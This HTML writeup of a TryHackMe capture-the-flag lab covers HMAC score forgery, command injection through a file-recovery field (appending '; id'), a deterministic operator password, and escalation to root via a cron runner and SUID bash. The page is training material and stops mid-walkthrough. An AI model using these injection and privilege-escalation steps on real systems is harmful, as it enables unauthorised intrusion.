@@ -1,0 +1,830 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SQ1: The Unwinnable Game — THM Sidequests 2026 Writeup</title>
+<meta name="description" content="TryHackMe Sidequests 2026 writeup: forge a client-side HMAC score, exploit command injection in a file-recovery endpoint, derive a deterministic operator password, and abuse an insecure maintenance runner to get root.">
+<meta name="theme-color" content="#f2f1ee" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0b0b0c" media="(prefers-color-scheme: dark)">
+<link rel="icon" href="https://cdn-images.tryhackme.com/room-icons/6093e17fa004d20049b6933e-1796019603930">
+<script>
+(function(){ try{ var t=localStorage.getItem('aoc-theme'); if(t==='light'||t==='dark') document.documentElement.dataset.theme=t; }catch(e){} })();
+</script>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Archivo:ital,wdth,wght@0,62..125,100..900&family=Geist+Mono:wght@400;500;700&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg:#f2f1ee; --bg-raised:#faf9f7; --bg-sunken:#e9e8e4;
+  --ink:#101014; --ink-strong:#000; --muted:#1010149e; --faint:#1010146b;
+  --line:#10101429; --line-strong:#10101466;
+  --accent:#2d81ff; --accent-ink:#1659c4;
+  --invert-bg:#101014; --invert-fg:#f2f1ee;
+  --app:#12a58a; --app-ink:#0a7563;
+  --font-display:"Archivo",system-ui,sans-serif;
+  --font-body:"Inter",system-ui,sans-serif;
+  --font-mono:"Geist Mono",ui-monospace,SFMono-Regular,Menlo,monospace;
+  color-scheme:light;
+}
+:root[data-theme="dark"]{
+  --bg:#0b0b0c; --bg-raised:#111214; --bg-sunken:#060607;
+  --ink:#f2f1ee; --ink-strong:#fff; --muted:#f2f1ee99; --faint:#f2f1ee61;
+  --line:#f2f1ee26; --line-strong:#f2f1ee66;
+  --accent:#2d81ff; --accent-ink:#74aaff;
+  --invert-bg:#fff; --invert-fg:#0b0b0c;
+  --app:#12a58a; --app-ink:#3fd6b8;
+  color-scheme:dark;
+}
+@media (prefers-color-scheme:dark){
+  :root:not([data-theme="light"]){
+    --bg:#0b0b0c; --bg-raised:#111214; --bg-sunken:#060607;
+    --ink:#f2f1ee; --ink-strong:#fff; --muted:#f2f1ee99; --faint:#f2f1ee61;
+    --line:#f2f1ee26; --line-strong:#f2f1ee66;
+    --accent:#2d81ff; --accent-ink:#74aaff;
+    --invert-bg:#fff; --invert-fg:#0b0b0c;
+    --app:#12a58a; --app-ink:#3fd6b8;
+    color-scheme:dark;
+  }
+}
+
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth;scroll-padding-top:112px;overflow-x:clip}
+body{background:var(--bg);color:var(--ink);font:400 16px/1.5 var(--font-body);-webkit-font-smoothing:antialiased;overflow-x:clip}
+img,svg{display:block}a{color:inherit}
+::selection{background:var(--accent);color:#fff}
+:focus-visible{outline:2px solid var(--accent);outline-offset:3px}
+
+.hud{font-family:var(--font-mono);font-size:11px;font-weight:500;letter-spacing:.15em;text-transform:uppercase}
+.faint{color:var(--faint)}.muted{color:var(--muted)}.app-hl{color:var(--app-ink)}
+.skip{position:absolute;left:16px;top:-48px;z-index:100;background:var(--invert-bg);color:var(--invert-fg);padding:10px 16px;font-family:var(--font-mono);font-size:12px;transition:top .2s}
+.skip:focus{top:12px}
+[data-reveal]{opacity:0;transform:translateY(14px);transition:opacity .65s cubic-bezier(.2,0,.2,1),transform .65s cubic-bezier(.2,0,.2,1)}
+[data-reveal].in{opacity:1;transform:none}
+@media (prefers-reduced-motion:reduce){[data-reveal]{opacity:1;transform:none;transition:none}html{scroll-behavior:auto}}
+
+.hdr{position:sticky;top:0;z-index:50;width:100%;border-bottom:1px solid var(--line);background:color-mix(in srgb,var(--bg) 95%,transparent);backdrop-filter:blur(6px);-webkit-backdrop-filter:blur(6px)}
+.hdr-in{display:flex;min-height:48px;align-items:stretch;justify-content:space-between}
+.hdr-left{display:flex;min-width:0;align-items:stretch}
+.brand-cell{display:flex;align-items:center;gap:10px;border-right:1px solid var(--line);padding:0 16px;text-decoration:none;color:var(--ink-strong)}
+.brand-cell:hover{opacity:.75}@media(min-width:640px){.brand-cell{padding:0 20px}}
+.brand-cell img{width:24px;height:24px;border-radius:6px;object-fit:cover}
+.mainnav{display:none;align-items:stretch}@media(min-width:1024px){.mainnav{display:flex}}
+.mainnav ul{display:flex;height:100%;align-items:stretch;list-style:none}
+.mainnav li{display:flex;align-items:stretch}
+.mainnav li.sep{margin-left:6px;border-left:1px solid var(--line);padding-left:6px}
+.navlink{display:flex;height:100%;align-items:center;padding:0 10px;font-family:var(--font-mono);font-size:11px;font-weight:500;letter-spacing:.15em;text-transform:uppercase;white-space:nowrap;color:var(--muted);text-decoration:none}
+.navlink>span{display:flex;align-items:center;gap:6px;padding:2px 6px}
+.navlink:hover{color:var(--ink)}.navlink:hover>span,.navlink.active>span{background:var(--invert-bg);color:var(--invert-fg)}
+.hdr-right{display:flex;flex:none;align-items:stretch}
+.right-cluster{display:none;align-items:stretch}@media(min-width:768px){.right-cluster{display:flex}}
+.iconcell{display:flex;width:48px;align-items:center;justify-content:center;border:0;border-left:1px solid var(--line);color:var(--muted);background:none;cursor:pointer;text-decoration:none;transition:background-color .12s,color .12s}
+.iconcell:hover{background:var(--invert-bg);color:var(--invert-fg)}
+.iconcell svg{width:16px;height:16px}
+.cell-burger{display:flex}@media(min-width:1024px){.cell-burger{display:none}}
+.cell-burger.open{background:var(--invert-bg);color:var(--invert-fg)}
+.hdr-cta{height:100%;padding:8px 20px;border:0;border-left:1px solid var(--line)}
+
+.btn{display:inline-flex;width:fit-content;align-items:center;justify-content:center;gap:8px;border-radius:0;font-family:var(--font-mono);font-size:11px;font-weight:700;line-height:1;letter-spacing:.12em;text-transform:uppercase;white-space:nowrap;text-decoration:none;cursor:pointer;transition:opacity .15s,background-color .15s,color .15s,border-color .15s}
+.btn svg{width:16px;height:16px;flex:none}
+.btn-primary{height:48px;padding:0 24px;border:1px solid transparent;background:var(--invert-bg);color:var(--invert-fg)}
+.btn-primary:hover{opacity:.82}
+.btn-outline{height:48px;padding:0 24px;border:1px solid var(--line-strong);background:var(--bg);color:var(--ink)}
+.btn-outline:hover{background:var(--invert-bg);color:var(--invert-fg);border-color:transparent}
+
+.mmenu{position:fixed;left:0;right:0;top:49px;bottom:0;z-index:45;background:var(--bg);display:none;flex-direction:column;overflow-y:auto}
+.mmenu.open{display:flex}
+.mmenu nav{padding:10px 0}
+.mmenu a.mlink{display:block;padding:15px 16px;font-family:var(--font-mono);font-size:11px;font-weight:500;letter-spacing:.15em;text-transform:uppercase;color:var(--ink);text-decoration:none}
+.mmenu a.mlink .chip{display:inline-block;background:var(--invert-bg);color:var(--invert-fg);padding:3px 7px}
+.mmenu-spacer{flex:1}
+.mmenu-cta{display:flex;height:48px;align-items:center;justify-content:center;background:var(--invert-bg);color:var(--invert-fg);font-family:var(--font-mono);font-size:11px;font-weight:700;letter-spacing:.15em;text-transform:uppercase;text-decoration:none}
+
+section{position:relative}
+.section-rule{position:absolute;left:0;right:0;top:0;height:1px;background:var(--line)}
+.frame{position:relative;margin:0 auto;max-width:1280px;border-left:1px solid var(--line);border-right:1px solid var(--line)}
+.tick{pointer-events:none;width:11px;height:11px;position:absolute;z-index:31}
+.tick::before,.tick::after{content:"";background:var(--line-strong);position:absolute}
+.tick::before{width:1px;top:5px;bottom:0;left:5px}
+.tick::after{height:1px;top:5px;left:0;right:0}
+.tick-l{top:-5px;left:-6px}.tick-r{top:-5px;right:-5px}
+.tick-in-tl{top:8px;left:8px;opacity:.6}.tick-in-tr{top:8px;right:8px;opacity:.6}
+.tick-in-bl{bottom:8px;left:8px;opacity:.6}.tick-in-br{bottom:8px;right:8px;opacity:.6}
+
+.eyebrow{position:sticky;top:48px;z-index:30;border-top:1px solid var(--line);border-bottom:1px solid var(--line);background:color-mix(in srgb,var(--bg) 60%,transparent);backdrop-filter:blur(12px);-webkit-backdrop-filter:blur(12px)}
+.eyebrow-in{display:flex;align-items:center;justify-content:space-between;gap:16px;padding:12px 24px}@media(min-width:768px){.eyebrow-in{padding:12px 40px}}
+.eyebrow .rhs{display:none}@media(min-width:640px){.eyebrow .rhs{display:block}}
+
+.hero-center{position:relative;overflow:hidden;display:flex;flex-direction:column;align-items:center;text-align:center;padding:56px 24px}@media(min-width:768px){.hero-center{padding:80px 40px}}
+.hero-center>*:not(.hero-banner){position:relative;z-index:1}
+.hero-banner{position:absolute;inset:0;z-index:0;pointer-events:none;overflow:hidden}
+.hero-banner img{width:100%;height:100%;object-fit:cover;object-position:center 28%;opacity:.32;filter:saturate(1.08) contrast(1.04);transform:scale(1.02)}
+:root[data-theme="dark"] .hero-banner img{opacity:.42}
+@media (prefers-color-scheme:dark){:root:not([data-theme="light"]) .hero-banner img{opacity:.42}}
+.hero-banner::after{content:"";position:absolute;inset:0;background:radial-gradient(ellipse 68% 52% at 50% 24%,color-mix(in srgb,var(--bg) 18%,transparent) 0%,color-mix(in srgb,var(--bg) 68%,transparent) 62%,var(--bg) 100%),linear-gradient(to bottom,color-mix(in srgb,var(--bg) 32%,transparent) 0%,color-mix(in srgb,var(--bg) 72%,transparent) 52%,var(--bg) 96%)}
+.app-badge{display:flex;flex-direction:column;align-items:center;gap:20px;margin-bottom:24px}
+.app-icon{width:96px;height:96px;border-radius:0;object-fit:contain;filter:drop-shadow(0 12px 28px rgba(0,0,0,.38)) drop-shadow(0 0 24px color-mix(in srgb,var(--app) 28%,transparent));border:0}@media(min-width:768px){.app-icon{width:112px;height:112px}}
+.app-name-row{display:flex;align-items:center;gap:12px}
+.num-pill{font-family:var(--font-mono);font-size:11px;font-weight:700;letter-spacing:.15em;background:var(--app);color:#000;padding:4px 8px}
+.app-wordmark{font-family:var(--font-display);font-weight:500;font-size:24px;letter-spacing:-.03em;color:var(--ink-strong)}
+.app-wordmark span{color:var(--app-ink)}
+
+.hero-center h1{max-width:896px;font-family:var(--font-display);font-weight:500;font-size:38px;line-height:1.02;letter-spacing:-.035em;color:var(--ink-strong)}
+@media(min-width:640px){.hero-center h1{font-size:48px}}
+@media(min-width:768px){.hero-center h1{font-size:60px}}
+@media(min-width:1024px){.hero-center h1{font-size:72px}}
+.hero-sub{margin-top:24px;max-width:576px;font-size:18px;line-height:1.65;color:var(--muted)}
+
+.hero-actions{margin-top:32px;display:flex;flex-direction:column;align-items:center;gap:20px;width:100%}
+.btnrow{display:flex;flex-wrap:wrap;justify-content:center;gap:12px;width:100%}
+@media(max-width:639px){.btnrow .btn{width:100%}}
+
+.share{display:grid;grid-template-columns:1fr 1fr;gap:1px;border:1px solid var(--line);background:var(--line)}
+@media(min-width:640px){.share{display:flex;width:fit-content}}
+.share-label{display:flex;height:36px;align-items:center;justify-content:center;background:var(--bg);padding:0 12px;color:var(--faint)}
+.btn-share{height:36px;padding:8px 12px;border:0;background:var(--bg);color:var(--muted)}
+.btn-share:hover{background:var(--invert-bg);color:var(--invert-fg)}
+.btn-share svg{width:14px;height:14px}
+
+.showcase{border-top:1px solid var(--line)}
+.showcase-bar{display:flex;align-items:center;justify-content:space-between;gap:16px;border-bottom:1px solid var(--line);padding:8px 24px}@media(min-width:768px){.showcase-bar{padding:8px 40px}}
+.showcase-stage{position:relative;background:var(--bg-sunken);padding:28px 24px}@media(min-width:768px){.showcase-stage{padding:48px 40px}}
+.pipeline-box{max-width:960px;margin:0 auto;border:1px solid var(--line);background:var(--bg);padding:28px}@media(min-width:768px){.pipeline-box{padding:36px}}
+.pipeline-grid{display:grid;gap:1px;background:var(--line);border:1px solid var(--line);margin-top:20px}
+@media(min-width:768px){.pipeline-grid{grid-template-columns:repeat(5,1fr)}}
+.pcell{background:var(--bg);padding:18px}
+.pcell .v{margin-top:8px;font-family:var(--font-display);font-weight:600;font-size:21px;letter-spacing:-.02em;color:var(--ink-strong)}
+.pcell p{margin-top:6px;font-size:13px;color:var(--muted);line-height:1.5}
+
+.sec-head{padding:56px 24px}@media(min-width:768px){.sec-head{padding:80px 40px}}
+.sec-head h2{max-width:768px;font-family:var(--font-display);font-weight:500;font-size:38px;line-height:1.02;letter-spacing:-.035em;color:var(--ink-strong)}
+@media(min-width:640px){.sec-head h2{font-size:48px}}
+@media(min-width:768px){.sec-head h2{font-size:60px}}
+.grid-3{display:grid;gap:1px;border-top:1px solid var(--line);background:var(--line);list-style:none}
+@media(min-width:768px){.grid-3{grid-template-columns:repeat(3,1fr)}}
+.gcard{background:var(--bg);padding:24px}@media(min-width:768px){.gcard{padding:32px}}
+.gcard-top{display:flex;align-items:center;justify-content:space-between;gap:16px}
+.gcard h3{margin-top:24px;font-family:var(--font-display);font-weight:500;font-size:24px;letter-spacing:-.02em;color:var(--ink-strong)}
+.gcard p{margin-top:8px;color:var(--muted);line-height:1.65;font-size:15px}
+
+.walk-grid{display:grid;gap:1px;background:var(--line);border-top:1px solid var(--line)}
+@media(min-width:1024px){.walk-grid{grid-template-columns:repeat(2,1fr)}}
+.wcard{background:var(--bg);padding:28px 24px}@media(min-width:768px){.wcard{padding:36px 40px}}
+.wcard-head{display:flex;align-items:center;justify-content:space-between;gap:16px;margin-bottom:16px}
+.wcard h3{font-family:var(--font-display);font-weight:500;font-size:26px;letter-spacing:-.025em;color:var(--ink-strong);margin-bottom:10px}
+.wcard p{color:var(--muted);line-height:1.7;font-size:15px}
+.wcard strong{color:var(--ink)}
+.inline-code{font-family:var(--font-mono);font-size:.88em;background:var(--bg-sunken);border:1px solid var(--line);padding:1px 5px;color:var(--ink)}
+
+.codeblock{border-top:1px solid var(--line);background:var(--bg-sunken)}
+.codebar{display:flex;align-items:center;justify-content:space-between;gap:16px;border-bottom:1px solid var(--line);padding:10px 24px}@media(min-width:768px){.codebar{padding:10px 40px}}
+.copy-btn{border:1px solid var(--line);background:var(--bg);color:var(--muted);font-family:var(--font-mono);font-size:10px;font-weight:700;letter-spacing:.12em;text-transform:uppercase;padding:7px 10px;cursor:pointer}
+.copy-btn:hover{background:var(--invert-bg);color:var(--invert-fg)}
+.codeblock pre{overflow-x:auto;padding:24px;font-family:var(--font-mono);font-size:13px;line-height:1.75;color:var(--ink)}@media(min-width:768px){.codeblock pre{padding:24px 40px}}
+.prompt{color:var(--app-ink);user-select:none}
+.cmt{color:var(--faint)}
+
+.table-wrap{border-top:1px solid var(--line);overflow-x:auto;background:var(--bg)}
+table{width:100%;border-collapse:collapse;font-size:14px}
+th,td{padding:14px 24px;text-align:left;border-bottom:1px solid var(--line);vertical-align:top}@media(min-width:768px){th,td{padding:14px 40px}}
+th{font-family:var(--font-mono);font-size:10px;font-weight:700;letter-spacing:.14em;text-transform:uppercase;color:var(--faint);background:var(--bg-sunken)}
+td{color:var(--muted)}td strong{color:var(--ink)}td code{font-family:var(--font-mono);font-size:.85em;background:var(--bg-sunken);border:1px solid var(--line);padding:1px 5px;color:var(--ink)}
+tr:last-child td{border-bottom:0}
+.tag-cell{font-family:var(--font-mono);font-size:10px;font-weight:700;letter-spacing:.1em;text-transform:uppercase;padding:3px 7px;border:1px solid var(--line);display:inline-block}
+.tag-cell.ok{color:var(--app-ink);border-color:color-mix(in srgb,var(--app) 45%,transparent);background:color-mix(in srgb,var(--app) 10%,transparent)}
+.tag-cell.warn{color:var(--accent-ink);border-color:color-mix(in srgb,var(--accent) 45%,transparent);background:color-mix(in srgb,var(--accent) 10%,transparent)}
+
+.split-cta{display:grid;gap:1px;background:var(--line)}
+@media(min-width:1024px){.split-cta{grid-template-columns:minmax(0,7fr) minmax(0,4fr)}}
+.split-panel{background:var(--bg);padding:24px;display:flex;flex-direction:column}@media(min-width:768px){.split-panel{padding:40px}}
+.split-panel h3{margin-top:20px;font-family:var(--font-display);font-weight:500;font-size:30px;line-height:1.05;letter-spacing:-.03em;color:var(--ink-strong)}@media(min-width:640px){.split-panel h3{font-size:36px}}
+.split-panel p{margin-top:16px;max-width:560px;line-height:1.65;color:var(--muted)}
+.check-row{margin-top:24px;display:flex;flex-wrap:wrap;gap:10px 24px;list-style:none}
+.check-row li{display:flex;align-items:center;gap:6px;color:var(--muted)}
+.check-row svg{width:14px;height:14px;color:var(--app-ink)}
+
+.flag-box{background:var(--invert-bg);color:var(--invert-fg);padding:24px;display:flex;flex-direction:column;justify-content:center}@media(min-width:768px){.flag-box{padding:40px}}
+.flag-box .hud{color:color-mix(in srgb,var(--invert-fg) 58%,transparent)}
+.flag-val{margin-top:14px;font-family:var(--font-mono);font-size:clamp(14px,1.9vw,20px);font-weight:700;line-height:1.5;word-break:break-all}
+.flag-box .btn{margin-top:22px;width:100%;height:48px;background:var(--app);color:#000;border:0}
+.flag-box .btn:hover{opacity:.85}
+
+.answers-grid{display:grid;gap:1px;background:var(--line);border-top:1px solid var(--line)}
+@media(min-width:768px){.answers-grid{grid-template-columns:repeat(2,1fr)}}
+@media(min-width:1280px){.answers-grid{grid-template-columns:repeat(3,1fr)}}
+.acard{background:var(--bg);padding:24px;display:flex;flex-direction:column;justify-content:space-between;gap:16px}
+.acard-q{font-size:15px;color:var(--muted);line-height:1.55;margin-top:10px}
+.acard-a{display:flex;align-items:center;justify-content:space-between;gap:12px;border-top:1px solid var(--line);padding-top:14px}
+.acard-val{font-family:var(--font-mono);font-size:13px;font-weight:700;color:var(--app-ink);word-break:break-word}
+
+footer{border-top:1px solid var(--line)}
+.fbottom{display:flex;flex-direction:column;gap:8px;padding:20px 24px}@media(min-width:768px){.fbottom{flex-direction:row;align-items:center;justify-content:space-between;padding:20px 40px}}
+</style>
+</head>
+<body>
+<a class="skip" href="#main">Skip to writeup</a>
+
+<header class="hdr">
+  <div class="hdr-in">
+    <div class="hdr-left">
+      <a class="brand-cell" href="aocsidequest2026.html" aria-label="Sidequests 2026 Hub">
+        <img src="https://cdn-images.tryhackme.com/room-icons/6093e17fa004d20049b6933e-1796019603930" alt="TryHackMe Sidequests 2026 SQ1 icon">
+        <span class="hud">Sidequests 2026 · SQ1</span>
+      </a>
+      <nav class="mainnav" aria-label="Main">
+        <ul>
+          <li><a class="navlink" href="aocsidequest2026.html"><span>Sidequests Hub</span></a></li>
+          <li><a class="navlink" href="#highlights"><span>Concepts</span></a></li>
+          <li><a class="navlink" href="#walkthrough"><span>Walkthrough</span></a></li>
+          <li><a class="navlink" href="#chain"><span>Exploit Chain</span></a></li>
+          <li class="sep"><a class="navlink active" href="#answers"><span>Flags</span></a></li>
+        </ul>
+      </nav>
+    </div>
+    <div class="hdr-right">
+      <div class="right-cluster">
+          <a class="btn btn-primary hdr-cta" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">Launch Room</a>
+        </div>
+        <button class="iconcell theme-btn" aria-label="Toggle color theme"></button>
+      <button class="iconcell cell-burger" id="menuBtn" aria-label="Open main menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" aria-hidden="true"><path d="M4 5h16"/><path d="M4 12h16"/><path d="M4 19h16"/></svg>
+      </button>
+    </div>
+  </div>
+</header>
+
+<div class="mmenu" id="mmenu" hidden>
+  <nav aria-label="Mobile">
+    <a class="mlink" href="aocsidequest2026.html">Sidequests Hub</a>
+    <a class="mlink" href="#highlights">Concepts</a>
+    <a class="mlink" href="#walkthrough">Walkthrough</a>
+    <a class="mlink" href="#chain">Exploit Chain</a>
+    <a class="mlink" href="#answers"><span class="chip">Flags</span></a>
+  </nav>
+  <div class="mmenu-spacer"></div>
+  <a class="mmenu-cta" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">Launch TryHackMe Room</a>
+</div>
+
+<main id="main">
+  <!-- 01 HERO -->
+  <section id="top">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">01</span><span class="faint" aria-hidden="true"> / </span>The Unwinnable Game</p>
+          <p class="hud faint rhs">TryHackMe Sidequests 2026 · SQ1 Writeup</p>
+        </div>
+      </div>
+
+      <div class="hero-center">
+        <div class="hero-banner" aria-hidden="true">
+          <img src="https://cdn-images.tryhackme.com/room-icons/6093e17fa004d20049b6933e-1796019680188" alt="" loading="eager" decoding="async" referrerpolicy="no-referrer">
+        </div>
+        <div class="app-badge" data-reveal>
+          <img class="app-icon" src="https://cdn-images.tryhackme.com/room-icons/6093e17fa004d20049b6933e-1796019603930" alt="TryHackMe Sidequests 2026 SQ1 Room Logo" loading="eager" decoding="async" referrerpolicy="no-referrer">
+          <div class="app-name-row">
+            <span class="num-pill">SQ1</span>
+            <span class="app-wordmark">Unwinnable<span>Game</span></span>
+          </div>
+        </div>
+
+        <h1 data-reveal>Nobody beats the <span class="app-hl">Yeti's</span> game.</h1>
+        <p class="hero-sub" data-reveal>
+          The Unwinnable Game is the start of Sidequests 2026 — a Bandit Yeti whack-a-mole game that can't be won honestly. Forge the client-side signature, break into the relay through command injection, and ride a deterministic password straight to root.
+        </p>
+
+        <div class="hero-actions" data-reveal>
+          <div class="btnrow">
+            <a class="btn btn-primary" href="#walkthrough">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 17V3"/><path d="m6 11 6 6 6-6"/><path d="M19 21H5"/></svg>
+              Read Walkthrough
+            </a>
+            <button class="btn btn-outline copy-flag" type="button" data-flag-index="0">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
+              <span>Copy First Flag</span>
+            </button>
+            <a class="btn btn-outline" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M7 7h10v10"/><path d="M7 17 17 7"/></svg>
+              TryHackMe Room
+            </a>
+          </div>
+          <p class="hud faint">HMAC Forgery &middot; Command Injection &middot; Deterministic Creds &middot; Insecure Task Runner &middot; Root</p>
+          <div class="share">
+            <span class="hud share-label">Share</span>
+            <button class="btn btn-share" id="copyRoomBtn" type="button">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
+              <span id="copyRoomLabel" aria-live="polite">Copy room link</span>
+            </button>
+            <a class="btn btn-share" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">THM</a>
+          </div>
+        </div>
+      </div>
+
+      <figure class="showcase">
+        <div class="showcase-bar">
+          <figcaption class="hud faint">Cypher Stream Relay &middot; Attack Summary</figcaption>
+          <p class="hud faint">relay &rarr; operator &rarr; root</p>
+        </div>
+        <div class="showcase-stage">
+          <span aria-hidden="true" class="tick tick-in-tl"></span>
+          <span aria-hidden="true" class="tick tick-in-tr"></span>
+          <span aria-hidden="true" class="tick tick-in-bl"></span>
+          <span aria-hidden="true" class="tick tick-in-br"></span>
+          <div class="pipeline-box">
+            <p class="hud app-hl">Five-Stage Compromise &middot; relay (uid 1001) &rarr; operator (uid 1002) &rarr; root</p>
+            <div class="pipeline-grid">
+              <div class="pcell">
+                <p class="hud faint">01 · Secret</p>
+                <p class="v">game.js</p>
+                <p>HMAC key shipped to the client, lets any score be signed.</p>
+              </div>
+              <div class="pcell">
+                <p class="hud faint">02 · RCE</p>
+                <p class="v">/api/recover</p>
+                <p>Household field dropped straight into a shell command.</p>
+              </div>
+              <div class="pcell">
+                <p class="hud faint">03 · Creds</p>
+                <p class="v">keygen.py</p>
+                <p>Operator password = sha256(hostname + fixed salt)[:16].</p>
+              </div>
+              <div class="pcell">
+                <p class="hud faint">04 · Runner</p>
+                <p class="v">cron (root)</p>
+                <p>Executes any file operator drops in its maintenance queue.</p>
+              </div>
+              <div class="pcell">
+                <p class="hud faint">05 · Root</p>
+                <p class="v">SUID bash</p>
+                <p>Dropped script sets the SUID bit &rarr; <code>bash -p</code>.</p>
+              </div>
+            </div>
+          </div>
+        </div>
+      </figure>
+    </div>
+  </section>
+
+  <!-- 02 HIGHLIGHTS -->
+  <section id="highlights">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">02</span><span class="faint" aria-hidden="true"> / </span>Concepts</p>
+          <p class="hud faint rhs">Web App &amp; Linux Privesc Fundamentals</p>
+        </div>
+      </div>
+
+      <div class="sec-head">
+        <h2 data-reveal>What's <span class="app-hl">inside</span>.</h2>
+      </div>
+
+      <ol class="grid-3">
+        <li class="gcard" data-reveal>
+          <div class="gcard-top"><span></span><p class="hud faint">01</p></div>
+          <h3>Client-Side Trust</h3>
+          <p>Any secret shipped in JavaScript — <code>SCORE_SECRET</code> included — is public the moment it reaches the browser.</p>
+        </li>
+        <li class="gcard" data-reveal>
+          <div class="gcard-top"><span></span><p class="hud faint">02</p></div>
+          <h3>HMAC Signatures</h3>
+          <p>A valid signature only proves possession of the key, not that the score was earned honestly — if the key leaks, so does the win.</p>
+        </li>
+        <li class="gcard" data-reveal>
+          <div class="gcard-top"><span></span><p class="hud faint">03</p></div>
+          <h3>OS Command Injection</h3>
+          <p>User input concatenated into a shell string lets <code>;</code>, <code>|</code>, and <code>$()</code> chain arbitrary commands onto the intended one.</p>
+        </li>
+        <li class="gcard" data-reveal>
+          <div class="gcard-top"><span></span><p class="hud faint">04</p></div>
+          <h3>Deterministic Secrets</h3>
+          <p>Deriving a password from <code>hash(hostname + fixed_salt)</code> means it never changes across re-deployments — "no state to lose" also means no entropy to protect.</p>
+        </li>
+        <li class="gcard" data-reveal>
+          <div class="gcard-top"><span></span><p class="hud faint">05</p></div>
+          <h3>Insecure Task Runners</h3>
+          <p>A root-owned process that blindly executes anything an unprivileged account drops into a watched folder is a privilege-escalation primitive in disguise.</p>
+        </li>
+        <li class="gcard" data-reveal>
+          <div class="gcard-top"><span></span><p class="hud faint">06</p></div>
+          <h3>SUID Abuse</h3>
+          <p>Setting the SUID bit on <code>/bin/bash</code> from a root context, then running <code>bash -p</code>, keeps the effective UID at root in the shell.</p>
+        </li>
+      </ol>
+    </div>
+  </section>
+
+  <!-- 03 WALKTHROUGH -->
+  <section id="walkthrough">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">03</span><span class="faint" aria-hidden="true"> / </span>Walkthrough</p>
+          <p class="hud faint rhs">AttackBox &middot; Cypher Stream Relay</p>
+        </div>
+      </div>
+
+      <div class="sec-head">
+        <h2 data-reveal>Step-by-step <span class="app-hl">breach</span>.</h2>
+      </div>
+
+      <div class="walk-grid">
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 01</span><span class="hud faint">Recon</span></div>
+          <h3>Pull the Game's Source</h3>
+          <p>
+            <span class="inline-code">curl</span> the relay's <span class="inline-code">/static/game.js</span>. It hardcodes <strong>SCORE_SECRET</strong> and posts <span class="inline-code">{score, sig}</span> to <span class="inline-code">/api/score</span> — the comment in <span class="inline-code">app.py</span> even says the leak is the point.
+          </p>
+        </article>
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 02</span><span class="hud faint">Forge the win</span></div>
+          <h3>Sign a Winning Score</h3>
+          <p>
+            Compute <span class="inline-code">HMAC-SHA256(SCORE_SECRET, "100")</span> locally, then POST it straight to <span class="inline-code">/api/score</span> with <span class="inline-code">curl -c cookies.txt</span> so the winning session is saved for every request after.
+          </p>
+        </article>
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 03</span><span class="hud faint">First flag</span></div>
+          <h3>Open the Vault</h3>
+          <p>
+            Replay the saved cookie against <span class="inline-code">/vault</span>. The page drops the first flag and exposes a <strong>file recovery</strong> form that POSTs a <span class="inline-code">household</span> value to <span class="inline-code">/api/recover</span>.
+          </p>
+        </article>
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 04</span><span class="hud faint">RCE</span></div>
+          <h3>Inject Into the Recovery Script</h3>
+          <p>
+            <span class="inline-code">app.py</span> builds <span class="inline-code">"/opt/cypher-stream/recover.sh " + household</span> and runs it with <span class="inline-code">shell=True</span>. Appending <span class="inline-code">; id</span> or <span class="inline-code">| id</span> to <span class="inline-code">household</span> executes as <strong>relay</strong> (uid 1001).
+          </p>
+        </article>
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 05</span><span class="hud faint">Loot &amp; notes</span></div>
+          <h3>Grab Flags &amp; Read History</h3>
+          <p>
